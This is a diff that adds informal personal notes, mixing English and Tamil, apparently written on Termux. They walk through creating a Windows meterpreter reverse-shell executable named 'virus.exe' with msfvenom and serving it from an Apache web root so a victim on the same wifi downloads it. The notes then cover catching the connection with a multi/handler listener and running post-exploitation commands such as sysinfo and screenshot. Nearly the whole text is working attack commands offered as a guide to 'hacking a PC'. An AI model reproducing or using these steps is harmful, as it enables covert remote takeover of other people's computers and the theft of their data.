@@ -1,0 +1,72 @@
+/data/data/com.termux/files/home/m-wiz
+ *after downloading then you back the home folder
+ visit the folder&files*
+
+opening& closing:
+ cd metasploit-framework/   *(intha folder kulla msfconsole irukum -ls)
+ ./msfconsole
+ exit
+
+"virose creatation:"
+
+msfvenom
+
+*find ip addr ( virose genarating this are needed)
+
+ifconfig
+
+* search wlan0 column antha row la inet la addrs irukum
+*(./ mainna podonum,msfvenom &msfconsole ellame meterpreter kullatha iruku .
+ithellam tools eg:msfv,msfc)
+msfvenom -p windows/meterpreter/reverse_tcp LHOST=192. 168.1.7 LPORT=1234 -f exe -o virus.exe
+
+* extraking virous
+
+apt-get install apache2
+apachectl
+pwd
+cd share
+cd apache2
+ls
+cd default-site
+cd htdocs
+pwd
+cd ../../../../ *back to hime folder
+mv virus.exe share/apache2/default-site/htdocs/
+
+
+*Hacking an Pc
+
+* go the msfconsole.
+ 
+ ./msfconsole
+ use multi/handler
+ set PAYLOAD windows/meterpreter/reverse_tcp
+show options
+
+* ithula lhost &lport kamikum athula set pannonum lhost&lport
+
+set LHOST 192.168.1.7
+set LPORT 1234
+run
+
+* (namaloda web page la antha virose ha run panna 
+athula irukura virose athu search pannum set panna
+lhost,lport ha search pannum same wifi la irukura 
+device ha nama athuku set pannirukom . connect
+achuna "meterpreter >" varum)
+
+sysinfo
+
+* enter and exit
+
+run 
+exit
+background   *(background la wait pannum)
+sessions -l
+*(oru session kulla poguraku)
+sessions -i 4
+help
+screenshoert
+(*ithu ellamale help kulla irukum memory panna vendam
+ithu nama web site la irukum store agum)
